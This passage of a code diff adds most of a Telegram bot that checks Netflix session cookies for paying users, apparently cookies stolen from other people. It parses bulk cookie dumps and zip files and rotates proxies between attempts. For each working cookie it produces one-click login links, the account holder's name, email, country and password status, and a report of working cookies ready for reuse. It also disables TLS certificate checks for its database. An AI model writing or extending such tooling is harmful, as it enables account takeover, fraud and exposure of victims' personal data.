+                "pc_link": pc_link,
+                "mobile_link": mobile_link,
+                "tv_link": tv_link,
+                "mint_error": mint_error,
+                "cookies": cookies,
+                "message": "OK",
+            }
+
+        except (RequestException, ConnectionError, RemoteDisconnected):
+            next_proxy = get_next_proxy()
+            if next_proxy:
+                session.proxies.update({"http": next_proxy, "https": next_proxy})
+            time.sleep(1)
+            continue
+
+    return {"status": "error", "message": "Failed after {} retries".format(MAX_RETRIES)}
+
+
+
+def format_report(result):
+    """Single-check Telegram text."""
+    def yn(v):
+        if v is True:
+            return "Yes"
+        if v is False:
+            return "No"
+        if v is None:
+            return "?"
+        return str(v)
+
+    token = result.get("token") or ""
+    pc = result.get("pc_link") or (("https://netflix.com/?nftoken=" + token) if token else "")
+    mobile = result.get("mobile_link") or (("https://netflix.com/unsupported?nftoken=" + token) if token else "")
+    ios = result.get("tv_link") or (("https://netflix.com/tv2?nftoken=" + token) if token else "")
+
+    lines = []
+    lines.append("✅ Cookie is Valid!")
+    lines.append("")
+    if token:
+        lines.append("🔗 PC Login: " + pc)
+        lines.append("🔗 Mobile Login: " + mobile)
+        lines.append("🔗 TV Login: " + ios)
+        note = result.get("mint_error")
+        if note and "browser session not accepted" in str(note):
+            lines.append("")
+            lines.append("⚠️ Links minted but Netflix did not set a browser session.")
+    else:
+        err = result.get("mint_error") or "no token"
+        lines.append("❌ Login links failed: " + str(err))
+    lines.append("")
+    lines.append("📊 Account Details")
+    lines.append("──────────────────────")
+    lines.append("⚡ Status")
+    lines.append("📋 Membership: " + str(result.get("membership") or "UNKNOWN"))
+    lines.append("🏠 Household Active: " + yn(result.get("household_active")))
+    lines.append("▶️ Playback Allowed: " + yn(result.get("playback_allowed")))
+    lines.append("🟢 Has Service: " + yn(result.get("has_service")))
+    lines.append("⏸️ Paused: " + yn(result.get("paused")))
+    lines.append("⏳ Pending Pause: " + yn(result.get("pending_pause")))
+    lines.append("🛑 On Hold: " + yn(result.get("on_hold")))
+    lines.append("📺 Plan: " + str(result.get("plan") or "Unknown"))
+    lines.append("🖥️ Video Quality: " + str(result.get("video_quality") or "Unknown"))
+    lines.append("📡 Max Streams: " + str(result.get("max_streams") if result.get("max_streams") is not None else "?"))
+    lines.append("")
+    lines.append("👤 Profile / Plan")
+    lines.append("👤 Name: " + str(result.get("name") or "?"))
+    lines.append("📧 Email: " + str(result.get("email") or "?"))
+    lines.append("🌍 Country: " + str(result.get("country") or "?"))
+    lines.append("🗓️ Member Since: " + str(result.get("member_since") or "?"))
+    lines.append("👑 Account Owner: " + yn(result.get("account_owner")))
+    lines.append("👥 Extra Members: " + yn(result.get("extra_members")))
+    lines.append("➕ Extra Member Slots: " + str(result.get("extra_member_slots") if result.get("extra_member_slots") is not None else "?"))
+    lines.append("🎭 Profiles: " + str(result.get("profiles") if result.get("profiles") is not None else "?"))
+    lines.append("📣 Ads Plan: " + yn(result.get("ads_plan")))
+    lines.append("🎁 Free Trial: " + yn(result.get("free_trial")))
+    lines.append("🤝 Partner Billed: " + yn(result.get("partner_billed")))
+    lines.append("🔑 Password Status: " + str(result.get("password_status") or "?"))
+    if result.get("credits_remaining") is not None:
+        lines.append("")
+        lines.append("💳 Credits remaining: " + str(result.get("credits_remaining")))
+    return "\n".join(lines)
+
+
+def format_bulk_block(result, source="batch"):
+    """One account block for bulk report file (working only)."""
+    def yn(v):
+        if v is True:
+            return "Yes"
+        if v is False:
+            return "No"
+        if v is None:
+            return "?"
+        return str(v)
+
+    ts = datetime.now(timezone.utc).isoformat()
+    token = result.get("token") or ""
+    pc = result.get("pc_link") or (("https://netflix.com/?nftoken=" + token) if token else "")
+    mobile = result.get("mobile_link") or (("https://netflix.com/unsupported?nftoken=" + token) if token else "")
+    ios = result.get("tv_link") or (("https://netflix.com/tv2?nftoken=" + token) if token else "")
+    status = "SUCCESS" if result.get("status") == "working" else str(result.get("status") or "FAIL").upper()
+
+    lines = []
+    lines.append("══════════════════════════════════════════════════")
+    lines.append("🍿 Netflix Cookie Check Report")
+    lines.append("═══════════════════════════════════")
+    lines.append("✅ Status      : " + status)
+    lines.append("📥 Source      : " + source)
+    lines.append("📅 Timestamp   : " + ts)
+    if token:
+        lines.append("🔗 PC Login    : " + pc)
+        lines.append("🔗 Mobile Login: " + mobile)
+        lines.append("🔗 TV Login   : " + ios)
+    else:
+        lines.append("❌ Login links : " + str(result.get("mint_error") or "none"))
+    lines.append("📊 Account Details")
+    lines.append("──────────────────────")
+    lines.append("⚡ Status")
+    lines.append("  📋 Membership: " + str(result.get("membership") or "UNKNOWN"))
+    lines.append("  🏠 Household Active: " + yn(result.get("household_active")))
+    lines.append("  ▶️ Playback Allowed: " + yn(result.get("playback_allowed")))
+    lines.append("  🟢 Has Service: " + yn(result.get("has_service")))
+    lines.append("  ⏸️ Paused: " + yn(result.get("paused")))
+    lines.append("  ⏳ Pending Pause: " + yn(result.get("pending_pause")))
+    lines.append("  🛑 On Hold: " + yn(result.get("on_hold")))
+    lines.append("  📺 Plan: " + str(result.get("plan") or "Unknown"))
+    lines.append("  🖥️ Video Quality: " + str(result.get("video_quality") or "Unknown"))
+    lines.append("  📡 Max Streams: " + str(result.get("max_streams") if result.get("max_streams") is not None else "?"))
+    lines.append("👤 Profile / Plan")
+    lines.append("👤 Name: " + str(result.get("name") or "?"))
+    lines.append("  📧 Email: " + str(result.get("email") or "?"))
+    lines.append("  🌍 Country: " + str(result.get("country") or "?"))
+    lines.append("  🗓️ Member Since: " + str(result.get("member_since") or "?"))
+    lines.append("  👑 Account Owner: " + yn(result.get("account_owner")))
+    lines.append("  👥 Extra Members: " + yn(result.get("extra_members")))
+    lines.append("  ➕ Extra Member Slots: " + str(result.get("extra_member_slots") if result.get("extra_member_slots") is not None else "?"))
+    lines.append("  🎭 Profiles: " + str(result.get("profiles") if result.get("profiles") is not None else "?"))
+    lines.append("  📣 Ads Plan: " + yn(result.get("ads_plan")))
+    lines.append("  🎁 Free Trial: " + yn(result.get("free_trial")))
+    lines.append("  🤝 Partner Billed: " + yn(result.get("partner_billed")))
+    lines.append("  🔑 Password Status: " + str(result.get("password_status") or "?"))
+    lines.append("🍪 Cookie (Netscape Format)")
+    lines.append("───────────────────────────────────")
+    jar = cookies_to_netscape(result.get("cookies") or [])
+    lines.append(jar.rstrip())
+    lines.append("")
+    return "\n".join(lines)
+
+
+def split_cookie_bundles(raw):
+    """Split multi-cookie paste/file into list of cookie-list bundles."""
+    if isinstance(raw, (bytes, bytearray)):
+        raw = raw.decode("utf-8", errors="ignore")
+    text = str(raw).replace("\r\n", "\n").replace("\r", "\n")
+
+    # Prefer splitting on repeated Netscape headers
+    parts = re.split(r'(?m)(?=^# Netscape HTTP Cookie File)', text)
+    parts = [p.strip() for p in parts if p.strip()]
+    bundles = []
+    if len(parts) > 1:
+        for part in parts:
+            c = load_cookies(part)
+            if c:
+                bundles.append(c)
+        if bundles:
+            return bundles
+
+    # Split Netscape by each NetflixId line into its own bundle
+    lines = text.split("\n")
+    current = []
+    found_any = False
+    for line in lines:
+        stripped = line.strip()
+        is_nf = False
+        if "\t" in line or re.search(r"\sNetflixId\s", " " + line):
+            fields = line.split("\t") if "\t" in line else line.split()
+            if len(fields) >= 7 and fields[5] == "NetflixId":
+                is_nf = True
+            elif len(fields) >= 6 and fields[-2] == "NetflixId":
+                is_nf = True
+        if re.match(r"^NetflixId=", stripped):
+            is_nf = True
+        if is_nf and current:
+            c = load_cookies("\n".join(current))
+            if c:
+                bundles.append(c)
+                found_any = True
+            current = [line]
+        else:
+            current.append(line)
+    if current:
+        c = load_cookies("\n".join(current))
+        if c:
+            bundles.append(c)
+            found_any = True
+    if found_any and len(bundles) > 1:
+        return bundles
+
+    # single
+    c = load_cookies(text)
+    return [c] if c else []
+
+
+def reply_result(status_msg, result, update, context):
+    try:
+        st = (result or {}).get("status")
+        bump_user_stats(update.effective_user.id, status=st)
+        touch_user(update, action="check_"+str(st or "unknown"))
+    except Exception:
+        pass
+    if result["status"] == "working":
+        status_msg.edit_text(format_report(result))
+        return
+    if result["status"] == "expired":
+        status_msg.edit_text("EXPIRED -- {}".format(result.get("message", "")))
+        return
+    if result["status"] == "duplicate":
+        status_msg.edit_text("DUPLICATE -- {}".format(result.get("message", "")))
+        return
+    status_msg.edit_text("ERROR -- {}".format(result.get("message", "")))
+
+
+
+def _mongo_db():
+    global _MONGO_CLIENT
+    if not MONGO_URI:
+        raise RuntimeError("MONGO_URI env var missing")
+    if _MONGO_CLIENT is None:
+        # tlsAllowInvalidCertificates: local Windows clock skew / corporate MITM
+        # often throws "certificate is not yet valid" against Atlas.
+        kwargs = {
+            "serverSelectionTimeoutMS": 12000,
+            "connectTimeoutMS": 12000,
+            "socketTimeoutMS": 20000,
+            "tls": True,
+            "tlsAllowInvalidCertificates": True,
+            "retryWrites": True,
+        }
+        try:
+            _MONGO_CLIENT = MongoClient(MONGO_URI, **kwargs)
+            _MONGO_CLIENT.admin.command("ping")
+        except TypeError:
+            # very old pymongo: drop unknown kwargs
+            kwargs.pop("tlsAllowInvalidCertificates", None)
+            kwargs.pop("tls", None)
+            kwargs["ssl"] = True
+            kwargs["ssl_cert_reqs"] = 0  # ssl.CERT_NONE
+            _MONGO_CLIENT = MongoClient(MONGO_URI, **kwargs)
+            _MONGO_CLIENT.admin.command("ping")
+    return _MONGO_CLIENT[MONGO_DB]
+
+
+def _credits_col():
+    global _CREDITS_COL
+    if _CREDITS_COL is not None:
+        return _CREDITS_COL
+    col = _mongo_db()["credits"]
+    col.create_index("user_id", unique=True)
+    _CREDITS_COL = col
+    return col
+
+
+def _users_col():
+    global _USERS_COL
+    if _USERS_COL is not None:
+        return _USERS_COL
+    col = _mongo_db()["users"]
+    col.create_index("user_id", unique=True)
+    _USERS_COL = col
+    return col
+
+
+def _activity_col():
+    global _ACTIVITY_COL
+    if _ACTIVITY_COL is not None:
+        return _ACTIVITY_COL
+    col = _mongo_db()["activity"]
+    col.create_index([("user_id", 1), ("ts", -1)])
+    col.create_index("ts")
+    _ACTIVITY_COL = col
+    return col
+
+
+def _now_iso():
+    return datetime.now(timezone.utc).isoformat()
+
+
+def touch_user(update, action=None, extra=None):
+    """Upsert full telegram user profile + optional activity row."""
+    try:
+        u = update.effective_user
+        if u is None:
+            return
+        uid = int(u.id)
+        chat = update.effective_chat
+        now = _now_iso()
+        profile = {
+            "user_id": uid,
+            "username": u.username or "",
+            "first_name": u.first_name or "",
+            "last_name": u.last_name or "",
+            "language_code": getattr(u, "language_code", None) or "",
+            "is_bot": bool(getattr(u, "is_bot", False)),
+            "is_admin": is_admin(uid),
+            "chat_id": int(chat.id) if chat is not None else uid,
+            "last_seen": now,
+            "last_action": action or "touch",
+        }
+        if extra and isinstance(extra, dict):
+            profile.update(extra)
+        _users_col().update_one(
+            {"user_id": uid},
+            {
+                "$set": profile,
+                "$setOnInsert": {
+                    "created_at": now,
+                    "checks_total": 0,
+                    "checks_ok": 0,
+                    "checks_expired": 0,
+                    "checks_error": 0,
+                    "credits_spent": 0,
+                },
+            },
+            upsert=True,
+        )
+        if action:
+            row = {
+                "user_id": uid,
+                "username": u.username or "",
+                "action": action,
+                "ts": now,
+            }
+            if extra and isinstance(extra, dict):
+                row["extra"] = extra
+            _activity_col().insert_one(row)
+    except Exception:
+        pass
+
+
+def bump_user_stats(user_id, status=None, spent=0):
+    try:
+        uid = int(user_id)
+        inc = {}
+        if spent:
+            inc["credits_spent"] = int(spent)
+        if status == "working":
+            inc["checks_total"] = 1
+            inc["checks_ok"] = 1
+        elif status == "expired":
+            inc["checks_total"] = 1
+            inc["checks_expired"] = 1
+        elif status in ("error", "duplicate"):
+            inc["checks_total"] = 1
+            inc["checks_error"] = 1
+        elif status is None and spent:
+            pass
+        else:
+            if status:
+                inc["checks_total"] = 1
+        if not inc:
+            return
+        _users_col().update_one(
+            {"user_id": uid},
+            {"$inc": inc, "$set": {"last_seen": _now_iso()}},
+            upsert=True,
+        )
+    except Exception:
+        pass
+
+
+def get_credits(user_id):
+    try:
+        doc = _credits_col().find_one({"user_id": int(user_id)})
+        if not doc:
+            return 0
+        return int(doc.get("balance") or 0)
+    except Exception:
+        return 0
+
+
+def add_credits(user_id, amount):
+    amount = int(amount)
+    col = _credits_col()
+    doc = col.find_one_and_update(
+        {"user_id": int(user_id)},
+        {
+            "$inc": {"balance": amount},
+            "$set": {"updated_at": _now_iso()},
+            "$setOnInsert": {"user_id": int(user_id), "created_at": _now_iso()},
+        },
+        upsert=True,
+        return_document=ReturnDocument.AFTER,
+    )
+    bal = int((doc or {}).get("balance") or 0)
+    if bal < 0:
+        col.update_one({"user_id": int(user_id)}, {"$set": {"balance": 0, "updated_at": _now_iso()}})
+        return 0
+    return bal
+
+
+def set_credits(user_id, amount):
+    amount = max(0, int(amount))
+    _credits_col().update_one(
+        {"user_id": int(user_id)},
+        {
+            "$set": {
+                "user_id": int(user_id),
+                "balance": amount,
+                "updated_at": _now_iso(),
+            },
+            "$setOnInsert": {"created_at": _now_iso()},
+        },
+        upsert=True,
+    )
+    return amount
+
+
+def take_credit(user_id):
+    """Deduct 1 credit. Admins free. Returns (ok, balance_after)."""
+    if is_admin(user_id):
+        return True, get_credits(user_id)
+    try:
+        doc = _credits_col().find_one_and_update(
+            {"user_id": int(user_id), "balance": {"$gte": 1}},
+            {"$inc": {"balance": -1}, "$set": {"updated_at": _now_iso()}},
+            return_document=ReturnDocument.AFTER,
+        )
+    except Exception:
+        return False, 0
+    if not doc:
+        return False, get_credits(user_id)
+    try:
+        bump_user_stats(user_id, spent=1)
+    except Exception:
+        pass
+    return True, int(doc.get("balance") or 0)
+
+
+def is_admin(user_id):
+    try:
+        return int(user_id) in ADMIN_IDS
+    except Exception:
+        return False
+
+
+
+def main_keyboard(user_id=None):
+    """Reply keyboard with Bot API 9.4 styles. Start on top row."""
+    # primary=blue, success=green, danger=red
+    # Unicode emojis in text (work for all). icon_custom_emoji_id needs Premium + real IDs.
+    rows = [
+        [{"text": "🏠 Start", "style": "success"}],
+        [
+            {"text": "✅ Single Check", "style": "success"},
+            {"text": "📦 Bulk Check", "style": "primary"},
+        ],
+        [
+            {"text": "❌ Cancel Bulk", "style": "danger"},
+            {"text": "💳 My Credits", "style": "primary"},
+        ],
+        [
+            {"text": "📊 Status", "style": "primary"},
+            {"text": "ℹ️ Help", "style": "primary"},
+        ],
+    ]
+    if user_id is not None and is_admin(user_id):
+        rows.append(
+            [
+                {"text": "🎁 Grant", "style": "success"},
+                {"text": "⚙️ Set Credits", "style": "primary"},
+                {"text": "👤 User Credits", "style": "primary"},
+            ]
+        )
+    return {
+        "keyboard": rows,
+        "resize_keyboard": True,
+        "one_time_keyboard": False,
+    }
+
+
+def get_mode(user_id):
+    return USER_MODE.get(user_id)  # None = idle, must pick /chk or /bulk
+
+
+def start(update, context):
+    uid = update.effective_user.id
+    touch_user(update, action="start")
+    USER_MODE[uid] = None
+    bal = get_credits(uid)
+    bal_s = "unlimited (admin)" if is_admin(uid) else str(bal)
+    update.message.reply_text(
+        "Netflix Cookie Checker\n\n"
+        "Credits: {}\n\n"
+        "Pick a button first, then send cookies.\n"
+        "1 credit = 1 cookie check (single or each in bulk).\n"
+        "Cookies sent without Single/Bulk are ignored.\n\n"
+        "Single Check — one cookie, text result\n"
+        "Bulk Check — many cookies / zip, report file\n"
+        "Cancel Bulk — stop active bulk + clear queue\n"
+        "My Credits — show balance\n"
+        "Start — reset mode + show menu\n\n"
+        "Admin: Grant / Set Credits / User Credits\n"
+        "Only one bulk runs at a time; others queue.".format(bal_s),
+        reply_markup=main_keyboard(uid),
+    )
+
+
+def cmd_chk(update, context):
+    uid = update.effective_user.id
+    touch_user(update, action="mode_chk")
+    USER_MODE[uid] = "chk"
+    bal = get_credits(uid)
+    bal_s = "unlimited (admin)" if is_admin(uid) else str(bal)
+    update.message.reply_text(
+        "Mode: Single Check.\nCredits: {}\nSend one cookie file or paste text.".format(bal_s),
+        reply_markup=main_keyboard(update.effective_user.id),
+    )
+
+
+def cmd_bulk(update, context):
+    uid = update.effective_user.id
+    touch_user(update, action="mode_bulk")
+    USER_MODE[uid] = "bulk"
+    bal = get_credits(uid)
+    bal_s = "unlimited (admin)" if is_admin(uid) else str(bal)
+    update.message.reply_text(
+        "Mode: Bulk Check.\nCredits: {}\n"
+        "Send a file / zip / paste with many cookies.\n"
+        "1 credit charged per cookie checked.\n"
+        "Working hits only → report .txt".format(bal_s),
+        reply_markup=main_keyboard(update.effective_user.id),
+    )
+
+
+def status(update, context):
+    uid = update.effective_user.id
+    bal = get_credits(uid)
+    bal_s = "unlimited (admin)" if is_admin(uid) else str(bal)
+    update.message.reply_text(
+        "Mode: {}\nCredits: {}\nSeen fingerprints: {}\nProxies: {}\nBulk running: {}\nQueue: {}".format(
+            get_mode(uid) or "idle",
+            bal_s,
+            len(SEEN_FINGERPRINTS),
+            len(VALID_PROXIES),
+            "yes" if BULK_RUNNING else "no",
+            len(BULK_QUEUE),
+        ),
+        reply_markup=main_keyboard(update.effective_user.id),
+    )
+
+
+def clear_fingerprints(update, context):
+    if not is_admin(update.effective_user.id):
+        update.message.reply_text("Admin only.")
+        return
+    SEEN_FINGERPRINTS.clear()
+    update.message.reply_text("Fingerprints cleared.")
+
+
+def cmd_credits(update, context):
+    uid = update.effective_user.id
+    args = context.args if context.args else []
+    if args and is_admin(uid):
+        try:
+            target = int(args[0])
+        except Exception:
+            update.message.reply_text("Usage: /credits [user_id]")
+            return
+        update.message.reply_text("User {} credits: {}".format(target, get_credits(target)))
+        return
+    bal = get_credits(uid)
+    bal_s = "unlimited (admin)" if is_admin(uid) else str(bal)
+    update.message.reply_text("Your credits: {}".format(bal_s), reply_markup=main_keyboard(update.effective_user.id))
+
+
+def cmd_grant(update, context):
+    if not is_admin(update.effective_user.id):
+        update.message.reply_text("Admin only.")
+        return
+    args = context.args if context.args else []
+    if len(args) < 2:
+        update.message.reply_text(
+            "Usage:\n"
+            "/grant <user_id> <amount>   add credits\n"
+            "/setcredits <user_id> <amount>   set balance"
+        )
+        return
+    try:
+        target = int(args[0])
+        amount = int(args[1])
+    except Exception:
+        update.message.reply_text("user_id and amount must be integers.")
+        return
+    touch_user(update, action="grant", extra={"target": target, "amount": amount})
+    new_bal = add_credits(target, amount)
+    update.message.reply_text("Granted {} credits to {}.\nNew balance: {}".format(amount, target, new_bal))
+    try:
+        context.bot.send_message(
+            chat_id=target,
+            text="You received {} credits.\nBalance: {}".format(amount, new_bal),
+        )
+    except Exception:
+        pass
+
+
+def cmd_setcredits(update, context):
+    if not is_admin(update.effective_user.id):
+        update.message.reply_text("Admin only.")
+        return
+    args = context.args if context.args else []
+    if len(args) < 2:
+        update.message.reply_text("Usage: /setcredits <user_id> <amount>")
+        return
+    try:
+        target = int(args[0])
+        amount = int(args[1])
+    except Exception:
+        update.message.reply_text("user_id and amount must be integers.")
+        return
+    touch_user(update, action="setcredits", extra={"target": target, "amount": amount})
+    new_bal = set_credits(target, amount)
+    update.message.reply_text("Set user {} credits to {}.".format(target, new_bal))
+
+
+
+def run_single(update, context, data):
+    uid = update.effective_user.id
+    ok, bal = take_credit(uid)
+    if not ok:
+        update.message.reply_text(
+            "Not enough credits (need 1). Balance: {}\nAsk admin to /grant".format(bal),
+            reply_markup=main_keyboard(update.effective_user.id),
+        )
+        return
+    status_msg = update.message.reply_text(
+        "Checking... (credits left: {})".format("∞" if is_admin(uid) else bal)
+    )
+    if isinstance(data, list):
+        cookies = data
+    else:
+        cookies = load_cookies(data)
+    if not cookies:
+        # refund if parse fail
+        if not is_admin(uid):
+            add_credits(uid, 1)
+        status_msg.edit_text("Could not parse cookies from text.")
+        return
+    result = check_single_cookie(cookies)
+    reply_result(status_msg, result, update, context)
+
+
+
+def run_bulk_job(bot, chat_id, bundles, user_id):
+    global BULK_RUNNING
+    total = len(bundles)
+    working = 0
+    expired = 0
+    errors = 0
+    skipped = 0
+    blocks = []
+    progress_id = None
+    cancelled = False
+    BULK_CANCEL.clear()
+
+    try:
+        msg = bot.send_message(
+            chat_id=chat_id,
+            text="Bulk 0/{} | OK 0 | EXP 0 | ERR 0\n/cancel to stop · /chk still available.".format(total),
+        )
+        progress_id = msg.message_id
+    except Exception:
+        progress_id = None
+
+    def edit_progress(idx):
+        if not progress_id:
+            return
+        try:
+            bot.edit_message_text(
+                chat_id=chat_id,
+                message_id=progress_id,
+                text="Bulk {}/{} | OK {} | EXP {} | ERR {} | SKIP {}\n/cancel to stop · credits apply per cookie.".format(
+                    idx, total, working, expired, errors, skipped
+                ),
+            )
+        except Exception:
+            pass
+
+    idx = 0
+    for idx, cookies in enumerate(bundles, 1):
+        if BULK_CANCEL.is_set():
+            cancelled = True
+            break
+        ok, bal = take_credit(user_id)
+        if not ok:
+            skipped += total - idx + 1
+            try:
+                bot.send_message(
+                    chat_id=chat_id,
+                    text="Out of credits at {}/{}. Balance: 0. Remaining cookies skipped.".format(idx - 1, total),
+                )
+            except Exception:
+                pass
+            break
+        try:
+            result = check_single_cookie(cookies)
+            if not result.get("cookies"):
+                result["cookies"] = cookies
+            st = result.get("status")
+            if st == "working":
+                working += 1
+                blocks.append(format_bulk_block(result, source="batch"))
+            elif st == "expired":
+                expired += 1
+            else:
+                errors += 1
+        except Exception:
+            errors += 1
+        edit_progress(idx)
+
+    if progress_id:
+        try:
+            suffix = " (cancelled)" if cancelled else ""
+            bot.edit_message_text(
+                chat_id=chat_id,
+                message_id=progress_id,
+                text="Bulk done{} | OK {} | EXP {} | ERR {} | SKIP {}".format(
+                    suffix, working, expired, errors, skipped
+                ),
+            )
+        except Exception:
+            pass
+
+    if not blocks:
+        try:
+            bot.send_message(
+                chat_id=chat_id,
+                text="Bulk finished{}. No working cookies.".format(
+                    " (cancelled)" if cancelled else ""
+                ),
+            )
+        except Exception:
+            pass
+    else:
+        header = (
+            "Netflix Bulk Report\n"
+            "Working: {} | Expired: {} | Error: {} | Skipped: {}\n"
+            "Generated: {}\n\n"
+        ).format(
+            working,
+            expired,
+            errors,
+            skipped,
+            datetime.now(timezone.utc).isoformat(),
+        )
+        body = header + "\n".join(blocks)
+        bio = io.BytesIO(body.encode("utf-8"))
+        bio.name = "netflix_bulk_report.txt"
+        try:
+            bot.send_document(
+                chat_id=chat_id,
+                document=bio,
+                caption="Bulk done. Working cookies only: {}{}.".format(
+                    working, " (cancelled)" if cancelled else ""
+                ),
+            )
+        except Exception as exc:
+            try:
+                bot.send_message(chat_id=chat_id, text="Bulk finished but file send failed: {}".format(exc))
+            except Exception:
+                pass
+
+    with BULK_LOCK:
+        BULK_RUNNING = False
+        next_job = None
+        if BULK_QUEUE:
+            next_job = BULK_QUEUE.pop(0)
+        if next_job:
+            BULK_RUNNING = True
+            nbot, nchat, nbundles, nuid = next_job
+            t = threading.Thread(target=run_bulk_job, args=(nbot, nchat, nbundles, nuid))
+            t.daemon = True
+            t.start()
+            try:
+                nbot.send_message(chat_id=nchat, text="Queued bulk is starting now ({} cookies).".format(len(nbundles)))
+            except Exception:
+                pass
+
+
+def enqueue_bulk(bot, chat_id, bundles, user_id):
+    global BULK_RUNNING
+    with BULK_LOCK:
+        if BULK_RUNNING:
+            BULK_QUEUE.append((bot, chat_id, bundles, user_id))
+            pos = len(BULK_QUEUE)
+            try:
+                bot.send_message(
+                    chat_id=chat_id,
+                    text="Bulk queued at position {}. /cancel stops the active bulk only.".format(pos),
+                )
+            except Exception:
+                pass
+            return
+        BULK_RUNNING = True
+    t = threading.Thread(target=run_bulk_job, args=(bot, chat_id, bundles, user_id))
+    t.daemon = True
+    t.start()
+
+
+
+def cmd_cancel(update, context):
+    if not BULK_RUNNING and not BULK_QUEUE:
+        update.message.reply_text("No bulk running or queued.")
+        return
+    BULK_CANCEL.set()
+    # also clear queue?
+    cleared = 0
+    with BULK_LOCK:
+        cleared = len(BULK_QUEUE)
+        BULK_QUEUE[:] = []
+    update.message.reply_text(
+        "Cancel requested for active bulk.{}"
+        .format(" Cleared {} queued job(s).".format(cleared) if cleared else "")
+    )
+
+
+
+def extract_bundles_from_payload(data, filename=""):
+    """Return list of cookie bundles from raw upload (zip or text)."""
+    name = (filename or "").lower()
+    raw = data
+    if isinstance(raw, bytearray):
+        raw = bytes(raw)
+
+    bundles = []
+
+    # ZIP support
+    is_zip = name.endswith(".zip")
+    if not is_zip and isinstance(raw, (bytes, bytearray)):
+        is_zip = raw[:2] == b"PK"
+
+    if is_zip:
+        try:
+            with zipfile.ZipFile(io.BytesIO(raw)) as zf:
+                members = [i for i in zf.infolist() if not i.is_dir()]
+                # prefer .txt first
+                def sort_key(info):
+                    base = info.filename.lower()
+                    if base.endswith(".txt"):
+                        return 0
+                    if base.endswith(".netscape") or base.endswith(".cookies"):
+                        return 1
+                    return 2
+                members.sort(key=sort_key)
+                for info in members:
+                    base = info.filename.split("/")[-1]
+                    if base.startswith(".") or "__MACOSX" in info.filename:
+                        continue
+                    try:
+                        content = zf.read(info)
+                    except Exception:
+                        continue
+                    if not content or content[:2] == b"PK":
+                        continue
+                    try:
+                        text_content = content.decode("utf-8", errors="ignore")
+                    except Exception:
+                        continue
+                    # must look like cookies
+                    if "NetflixId" not in text_content and "netflix" not in text_content.lower():
+                        continue
+                    if not text_content.strip():
+                        continue
+                    file_bundles = split_cookie_bundles(text_content)
+                    if file_bundles:
+                        bundles.extend(file_bundles)
+                    else:
+                        one = load_cookies(text_content)
+                        if one:
+                            bundles.append(one)
+        except Exception as exc:
+            raise ValueError("zip read failed: {}".format(exc))
+        return bundles
+
+    # plain text / bytes
+    if isinstance(raw, (bytes, bytearray)):
+        text_content = raw.decode("utf-8", errors="ignore")
+    else:
+        text_content = str(raw)
+    return split_cookie_bundles(text_content)
+
+
+def handle_document(update, context):
+    doc = update.message.document
+    if not doc:
+        return
+
+    try:
+        file = context.bot.get_file(doc.file_id)
+        data = file.download_as_bytearray()
+    except Exception as e:
+        update.message.reply_text("Download failed: {}".format(e))
+        return
+
+    uid = update.effective_user.id
+    mode = get_mode(uid)
+    filename = doc.file_name or ""
+
+    if mode not in ("chk", "bulk"):
+        update.message.reply_text(
+            "Pick Single Check or Bulk Check first, then send the file.",
+            reply_markup=main_keyboard(update.effective_user.id),
+        )
+        return
+
+    try:
+        bundles = extract_bundles_from_payload(data, filename)
+    except Exception as e:
+        update.message.reply_text("Could not read file: {}".format(e))
+        return
+
+    if not bundles:
+        update.message.reply_text("Could not parse any cookies from file.")
+        return
+
+    if mode == "bulk":
+        USER_MODE[uid] = None
+        enqueue_bulk(context.bot, update.effective_chat.id, bundles, update.effective_user.id)
+        return
+
+    # single: first cookie only
+    USER_MODE[uid] = None
+    ok, bal = take_credit(uid)
+    if not ok:
+        update.message.reply_text(
+            "Not enough credits (need 1). Balance: {}\nAsk admin to /grant".format(bal),
+            reply_markup=main_keyboard(update.effective_user.id),
+        )
+        return
+    status_msg = update.message.reply_text(
+        "Checking... (credits left: {})".format("∞" if is_admin(uid) else bal)
+    )
+    result = check_single_cookie(bundles[0])
+    reply_result(status_msg, result, update, context)
+    if len(bundles) > 1:
+        update.message.reply_text(
+            "File had {} cookies. Single Check uses the first. Use Bulk Check for all.".format(len(bundles)),
+            reply_markup=main_keyboard(update.effective_user.id),
+        )
+
+
+def handle_text(update, context):
+    text_data = (update.message.text or "").strip()
+    uid = update.effective_user.id
+    low = text_data.lower()
+
+    # reply-keyboard buttons
+    # strip leading emoji / symbols for matching
+    norm = re.sub(r"^[^a-zA-Z/]+", "", low).strip()
+
+    if norm in ("single check", "/chk", "chk") or low.endswith("single check"):
+        return cmd_chk(update, context)
+    if norm in ("bulk check", "/bulk", "bulk") or low.endswith("bulk check"):
+        return cmd_bulk(update, context)
+    if norm in ("cancel bulk", "/cancel", "cancel") or low.endswith("cancel bulk"):
+        return cmd_cancel(update, context)
+    if norm in ("status", "/status") or low.endswith("status"):
+        return status(update, context)
+    if norm in ("my credits", "credits", "/credits") or low.endswith("my credits"):
+        return cmd_credits(update, context)
+    if norm in ("grant",) or low.endswith("grant"):
+        if not is_admin(uid):
+            update.message.reply_text("Admin only.")
+            return
+        update.message.reply_text(
+            "Grant credits:\n/grant <user_id> <amount>\n\nExample:\n/grant 123456789 50"
+        )
+        return
+    if norm in ("set credits", "setcredits") or low.endswith("set credits"):
+        if not is_admin(uid):
+            update.message.reply_text("Admin only.")
+            return
+        update.message.reply_text(
+            "Set exact balance:\n/setcredits <user_id> <amount>\n\nExample:\n/setcredits 123456789 100"
+        )
+        return
+    if norm in ("user credits",) or low.endswith("user credits"):
+        if not is_admin(uid):
+            update.message.reply_text("Admin only.")
+            return
+        update.message.reply_text(
+            "View user balance:\n/credits <user_id>\n\nExample:\n/credits 123456789"
+        )
+        return
+    if norm in ("clear", "/clear"):
+        return clear_fingerprints(update, context)
+    if norm in ("help", "/help", "/start", "start") or low.endswith("help") or low.endswith("start"):
+        return start(update, context)
+
+    mode = get_mode(uid)
+    if mode not in ("chk", "bulk"):
+        update.message.reply_text(
+            "Pick Single Check or Bulk Check first, then send cookies.",
+            reply_markup=main_keyboard(update.effective_user.id),
+        )
+        return
+
+    if mode == "bulk":
+        bundles = split_cookie_bundles(text_data)
+        if not bundles:
+            update.message.reply_text("Could not parse cookies from text.")
+            return
+        USER_MODE[uid] = None  # consume mode; bulk runs in background
+        enqueue_bulk(context.bot, update.effective_chat.id, bundles, update.effective_user.id)
+        return
+
+    # single
+    USER_MODE[uid] = None
+    run_single(update, context, text_data)
+
+
+def main():
+    global VALID_PROXIES
+    VALID_PROXIES = []
+    # optional proxy file
+    proxy_path = os.path.join(os.path.dirname(os.path.abspath(__file__)), "proxies.txt")
+    if os.path.isfile(proxy_path):
+        with open(proxy_path, "r") as fh:
+            for line in fh:
+                proxy = line.strip()
